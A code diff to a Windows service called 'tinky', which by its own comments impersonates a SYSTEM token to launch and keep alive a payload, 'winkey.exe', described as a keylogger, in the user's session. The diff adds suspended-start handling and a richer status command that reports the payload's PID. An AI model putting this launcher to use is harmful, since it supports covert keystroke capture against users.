@@ -11,6 +11,7 @@
 //   supervisor::run           session loop: launch, keep alive, hot update
 //   supervisor::launch        CreateProcessAsUser + session verification
 //   service_main / control    SCM plumbing
+//   payload_pid / state_name / start_name    richer `status` output
 //   cmd_install/start/stop/delete/status + kCommands table
 //
 // Registers the "tinky" service, impersonates a SYSTEM token taken from the
@@ -364,7 +365,6 @@ private:
         }
 
         child.reset(info.hProcess);
-        (void)::CloseHandle(info.hThread);
 
         // CreateProcessWithTokenW ignores the token's session and always uses the
         // caller's. A payload in session 0 would be a deaf keylogger, so check
@@ -376,12 +376,16 @@ private:
                                    child_session, session));
             (void)::TerminateProcess(child.get(), 1);
             child.reset();
+            (void)::CloseHandle(info.hThread);
             return false;
         }
 
         if (::AssignProcessToJobObject(job_.get(), child.get()) == FALSE) {
             log_.write(std::format(L"AssignProcessToJobObject failed ({})", ::GetLastError()));
         }
+        // The child was created suspended so it can be placed in the job first.
+        (void)::ResumeThread(info.hThread);
+        (void)::CloseHandle(info.hThread);
         return true;
     }
 
@@ -501,6 +505,57 @@ bool wait_state(SC_HANDLE service, DWORD wanted, DWORD timeout_ms) {
     return false;
 }
 
+// PID of a winkey.exe whose image is our payload, 0 when none is running.
+DWORD payload_pid() {
+    const std::wstring payload = paths::join(paths::module_directory(), kPayload);
+    handle             snapshot(::CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0));
+    if (!snapshot) {
+        return 0;
+    }
+    PROCESSENTRY32W entry{};
+    entry.dwSize = static_cast<DWORD>(sizeof(entry));
+    if (::Process32FirstW(snapshot.get(), &entry) == FALSE) {
+        return 0;
+    }
+    do {
+        if (::_wcsicmp(entry.szExeFile, kPayload) != 0) {
+            continue;
+        }
+        handle process(::OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE,
+                                     entry.th32ProcessID));
+        if (!process) {
+            continue;
+        }
+        std::wstring image(MAX_PATH * 2, L'\0');
+        DWORD        size = static_cast<DWORD>(image.size());
+        if (::QueryFullProcessImageNameW(process.get(), 0u, image.data(), &size) != FALSE) {
+            image.resize(size);
+            if (::_wcsicmp(image.c_str(), payload.c_str()) == 0) {
+                return entry.th32ProcessID;
+            }
+        }
+    } while (::Process32NextW(snapshot.get(), &entry) != FALSE);
+    return 0;
+}
+
+const wchar_t* state_name(DWORD state) {
+    static const wchar_t* names[] = { L"UNKNOWN", L"STOPPED", L"START_PENDING",
+                                      L"STOP_PENDING", L"RUNNING", L"CONTINUE_PENDING",
+                                      L"PAUSE_PENDING", L"PAUSED" };
+    return state < ARRAYSIZE(names) ? names[state] : L"UNKNOWN";
+}
+
+const wchar_t* start_name(DWORD start) {
+    switch (start) {
+    case SERVICE_BOOT_START:   return L"BOOT";
+    case SERVICE_SYSTEM_START: return L"SYSTEM";
+    case SERVICE_AUTO_START:   return L"AUTO";
+    case SERVICE_DEMAND_START: return L"DEMAND";
+    case SERVICE_DISABLED:     return L"DISABLED";
+    default:                   return L"UNKNOWN";
+    }
+}
+
 int cmd_install() {
     const sc_handle manager = open_manager(SC_MANAGER_CREATE_SERVICE);
     if (!manager) {
@@ -602,18 +657,40 @@ int cmd_delete() {
 }
 
 int cmd_status() {
-    return with_service(SERVICE_QUERY_STATUS, [](SC_HANDLE service) {
-        static const wchar_t* names[] = { L"UNKNOWN", L"STOPPED", L"START_PENDING",
-                                          L"STOP_PENDING", L"RUNNING", L"CONTINUE_PENDING",
-                                          L"PAUSE_PENDING", L"PAUSED" };
-        SERVICE_STATUS status{};
-        if (::QueryServiceStatus(service, &status) == FALSE) {
-            console::err(std::format(L"QueryServiceStatus failed ({}).", ::GetLastError()));
+    return with_service(SERVICE_QUERY_STATUS | SERVICE_QUERY_CONFIG, [](SC_HANDLE service) {
+        SERVICE_STATUS_PROCESS status{};
+        DWORD                  needed = 0;
+        if (::QueryServiceStatusEx(service, SC_STATUS_PROCESS_INFO,
+                                   reinterpret_cast<LPBYTE>(&status),
+                                   static_cast<DWORD>(sizeof(status)), &needed) == FALSE) {
+            console::err(std::format(L"QueryServiceStatusEx failed ({}).", ::GetLastError()));
             return 1;
         }
         console::out(std::format(L"Service (tinky) state: {}",
-                                 status.dwCurrentState <= 7 ? names[status.dwCurrentState]
-                                                            : L"UNKNOWN"));
+                                 state_name(status.dwCurrentState)));
+        console::out(std::format(L"  service pid: {}", status.dwProcessId));
+        console::out(std::format(L"  wait hint: {} ms, checkpoint: {}", status.dwWaitHint,
+                                 status.dwCheckPoint));
+
+        (void)::QueryServiceConfigW(service, nullptr, 0, &needed);
+        if (needed > 0) {
+            std::vector<BYTE> buffer(needed);
+            auto*             config = reinterpret_cast<QUERY_SERVICE_CONFIGW*>(buffer.data());
+            if (::QueryServiceConfigW(service, config, needed, &needed) != FALSE) {
+                console::out(std::format(L"  start type: {}", start_name(config->dwStartType)));
+                console::out(std::format(L"  image path: {}",
+                                         config->lpBinaryPathName != nullptr
+                                             ? config->lpBinaryPathName
+                                             : L""));
+            }
+        }
+
+        const DWORD payload = payload_pid();
+        if (payload != 0) {
+            console::out(std::format(L"  payload: {} pid {}", kPayload, payload));
+        } else {
+            console::out(L"  payload: not running");
+        }
         return 0;
     });
 }
